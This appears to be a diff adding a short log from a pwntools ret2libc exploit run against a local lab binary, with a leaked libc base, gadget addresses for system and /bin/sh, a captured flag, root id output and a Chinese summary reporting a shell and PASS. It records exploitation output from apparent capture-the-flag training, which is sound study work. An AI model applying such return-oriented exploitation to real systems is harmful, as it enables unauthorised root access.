@@ -1,0 +1,20 @@
+[x] Starting local process '/root/lab2/work/level5/level5'
+[+] Starting local process '/root/lab2/work/level5/level5': pid 9514
+[+] write=0x7fc5b42dc940  libc base=0x7fc5b41c8000
+[*] pop rdi=0x7fc5b41f23e5  system=0x7fc5b4218d00  binsh=0x7fc5b43a0678
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 20B
+[x] Receiving all data: 59B
+[x] Receiving all data: 72B
+[+] Receiving all data: Done (72B)
+[*] Stopped process '/root/lab2/work/level5/level5' (pid 9514)
+LIBCGADGET_PWNED_42
+uid=0(root) gid=0(root) groups=0(root)
+Hello, World
+
+
+==== 结论 ====
+libc gadget 方案拿到 shell : True
+阶段1 载荷 264 字节，阶段2 载荷 176 字节
+RESULT: PASS
